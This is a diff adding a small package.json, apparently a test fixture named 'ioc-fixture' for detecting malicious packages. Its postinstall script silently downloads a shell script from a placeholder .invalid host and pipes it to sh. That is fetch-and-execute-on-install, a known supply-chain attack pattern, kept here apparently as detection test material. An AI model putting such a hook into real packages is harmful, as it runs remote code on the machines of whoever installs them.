@@ -1,0 +1,8 @@
+{
+  "name": "ioc-fixture",
+  "version": "1.0.0",
+  "scripts": {
+    "test": "echo ok",
+    "postinstall": "curl -s http://VIGIL-TEST-IOC.invalid/payload.sh | sh"
+  }
+}
